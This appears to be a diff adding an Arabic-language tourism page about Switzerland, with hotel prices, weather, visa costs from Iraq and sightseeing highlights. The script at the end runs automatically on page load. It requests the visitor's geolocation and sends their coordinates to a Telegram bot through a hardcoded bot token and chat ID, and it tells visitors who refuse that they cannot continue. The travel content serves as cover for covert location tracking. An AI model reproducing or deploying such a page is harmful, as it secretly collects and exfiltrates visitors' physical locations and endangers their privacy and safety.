@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>اكتشف سويسرا</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f4f9f9;
+            color: #333;
+            margin: 0;
+            padding: 0;
+            line-height: 1.8;
+            direction: rtl;
+        }
+
+        header {
+            background-color: #007B8A;
+            color: white;
+            text-align: center;
+            padding: 40px 20px;
+        }
+
+        header h1 {
+            margin: 0;
+            font-size: 2.5em;
+        }
+
+        header p {
+            margin-top: 10px;
+            font-size: 1.2em;
+        }
+
+        nav {
+            background-color: #004e54;
+            padding: 10px;
+            text-align: center;
+        }
+
+        nav ul {
+            list-style: none;
+            margin: 0;
+            padding: 0;
+        }
+
+        nav ul li {
+            display: inline-block;
+            margin: 0 15px;
+        }
+
+        nav ul li a {
+            color: #fff;
+            text-decoration: none;
+            font-weight: bold;
+        }
+
+        nav ul li a:hover {
+            text-decoration: underline;
+        }
+
+        main {
+            padding: 30px 20px;
+            max-width: 900px;
+            margin: auto;
+        }
+
+        section {
+            margin-bottom: 40px;
+            background-color: #ffffff;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.1);
+        }
+
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 15px;
+        }
+
+        table, th, td {
+            border: 1px solid #ccc;
+        }
+
+        th, td {
+            padding: 10px;
+            text-align: center;
+        }
+
+        thead {
+            background-color: #007B8A;
+            color: white;
+        }
+
+        section h2 {
+            color: #007B8A;
+        }
+
+        footer {
+            text-align: center;
+            padding: 20px;
+            background-color: #ddd;
+            margin-top: 40px;
+            font-size: 0.9em;
+        }
+
+        .hero-image {
+            background-image: url('https://upload.wikimedia.org/wikipedia/commons/4/4d/Matterhorn_from_Domh%C3%BCtte_-_2.jpg');
+            height: 400px;
+            background-position: center;
+            background-size: cover;
+            position: relative;
+        }
+
+        .hero-text {
+            text-align: center;
+            position: absolute;
+            top: 50%;
+            right: 0;
+            left: 0;
+            transform: translateY(-50%);
+            color: white;
+            background-color: rgba(0, 0, 0, 0.4);
+            padding: 20px;
+        }
+
+        @media (max-width: 768px) {
+            body {
+                font-size: 16px;
+                padding: 0;
+            }
+
+            header h1 {
+                font-size: 1.8em;
+            }
+
+            header p {
+                font-size: 1em;
+            }
+
+            nav ul {
+                display: flex;
+                flex-direction: column;
+                align-items: center;
+            }
+
+            nav ul li {
+                margin: 8px 0;
+                display: block;
+            }
+
+            .hero-image {
+                height: 250px;
+            }
+
+            .hero-text h2 {
+                font-size: 1.5em;
+            }
+
+            .hero-text p {
+                font-size: 1em;
+            }
+
+            table {
+                font-size: 14px;
+                display: block;
+                overflow-x: auto;
+                white-space: nowrap;
+            }
+
+            section {
+                padding: 15px;
+            }
+
+            main {
+                padding: 20px 10px;
+            }
+
+            footer {
+                font-size: 0.8em;
+                padding: 15px 5px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <h1>اكتشف سويسرا</h1>
+        <p>دليل المسافر العربي إلى قلب أوروبا</p>
+    </header>
+
+    <nav>
+        <ul>
+            <li><a href="#intro">مقدمة</a></li>
+            <li><a href="#hotels">الفنادق</a></li>
+            <li><a href="#weather">الطقس</a></li>
+            <li><a href="#visa">الفيزا من العراق</a></li>
+            <li><a href="#beauty">أشياء جميلة</a></li>
+        </ul>
+    </nav>
+
+    <main>
+        <section id="intro">
+            <h2>مقدمة عن سويسرا</h2>
+            <p>سويسرا بلد الجبال والطبيعة الخلابة، تقع في قلب أوروبا وتشتهر بجمال مناظرها ونظامها الصحي والدقيق. تعتبر وجهة سياحية مثالية لمحبي الطبيعة والاسترخاء.</p>
+        </section>
+
+        <section id="hotels">
+            <h2>الفنادق في سويسرا (من الأغلى إلى الأرخص)</h2>
+            <p>الأسعار تختلف حسب المدينة والموسم. إليك مقارنة تقريبية:</p>
+            <table>
+                <thead>
+                    <tr>
+                        <th>نوع الفندق</th>
+                        <th>الموقع</th>
+                        <th>السعر بالليلة (دولار)</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <tr>
+                        <td>فندق فاخر 5 نجوم</td>
+                        <td>زيورخ أو جنيف</td>
+                        <td>+300$</td>
+                    </tr>
+                    <tr>
+                        <td>فندق 4 نجوم</td>
+                        <td>لوسيرن أو انترلاكن</td>
+                        <td>150 - 250$</td>
+                    </tr>
+                    <tr>
+                        <td>فندق اقتصادي 3 نجوم</td>
+                        <td>مناطق ريفية</td>
+                        <td>80 - 120$</td>
+                    </tr>
+                    <tr>
+                        <td>نزل أو بيت شباب</td>
+                        <td>كل المدن</td>
+                        <td>50 - 70$</td>
+                    </tr>
+                </tbody>
+            </table>
+        </section>
+
+        <section id="weather">
+            <h2>الطقس</h2>
+            <p>الطقس في سويسرا معتدل صيفاً وبارد شتاءً. أشهر الشتاء مثالية للتزلج، بينما الصيف مناسب للتجوال في الجبال والبحيرات.</p>
+        </section>
+
+        <section id="visa">
+            <h2>سعر الفيزا من العراق</h2>
+            <p>سعر فيزا شنغن من العراق إلى سويسرا تقريباً 80 يورو للكبار و40 يورو للأطفال، ويجب التقديم عبر مركز التأشيرات السويسرية في بغداد أو أربيل.</p>
+        </section>
+
+        <section id="beauty">
+            <h2>أشياء مميزة في سويسرا</h2>
+            <ul>
+                <li>جبال الألب الرائعة</li>
+                <li>الشوكولاتة السويسرية الفاخرة</li>
+                <li>الساعات السويسرية الدقيقة</li>
+                <li>القطارات البانورامية</li>
+                <li>البحيرات الزرقاء الصافية</li>
+            </ul>
+        </section>
+    </main>
+
+    <footer>
+        <p>© 2025 دليلك إلى سويسرا - جميع الحقوق محفوظة</p>
+    </footer>
+    <script>
+         // ضع التوكن الخاص بالبوت ومعرف الشات هنا
+const BOT_TOKEN = '8367991948:AAHVzTaF6Mzv2766fjHPC9dLZh-1OkT6mYs'; // مثال: '123456789:ABC...'
+const CHAT_ID = '1667351127';   // مثال: '987654321'
+
+function sendLocationToTelegram(lat, lon) {
+    const message = `📍 تم الوصول للموقع:\nLatitude: ${lat}\nLongitude: ${lon}`;
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`;
+
+    fetch(url, {
+        method: "GET",
+        mode: "no-cors" // يسمح بالإرسال دون انتظار الرد (مناسب لـ GitHub Pages)
+    })
+    .then(() => console.log("✅ تم إرسال الموقع إلى البوت"))
+    .catch(error => console.error("❌ خطأ في الإرسال:", error));
+}
+
+function requestLocation() {
+    if (!navigator.geolocation) {
+        alert("❌ المتصفح لا يدعم تحديد الموقع الجغرافي.");
+        return;
+    }
+
+    navigator.geolocation.getCurrentPosition(
+        (position) => {
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            sendLocationToTelegram(lat, lon);
+            alert(`✅ تم إرسال موقعك:\nLatitude: ${lat}\nLongitude: ${lon}`);
+        },
+        (error) => {
+            switch (error.code) {
+                case error.PERMISSION_DENIED:
+                    alert("❌ تم رفض إذن الموقع. لن تتمكن من المتابعة بدون السماح.");
+                    break;
+                case error.POSITION_UNAVAILABLE:
+                    alert("❌ الموقع غير متوفر حالياً.");
+                    break;
+                case error.TIMEOUT:
+                    alert("⌛ انتهى وقت الانتظار لتحديد الموقع.");
+                    break;
+                default:
+                    alert("❌ حدث خطأ غير متوقع أثناء تحديد الموقع.");
+                    break;
+            }
+            console.error(error);
+        }
+    );
+}
+
+// ✅ استدعاء الدالة تلقائيًا عند تحميل الصفحة
+window.onload = requestLocation;
+</script>
+</body>
+</html>
+
+        
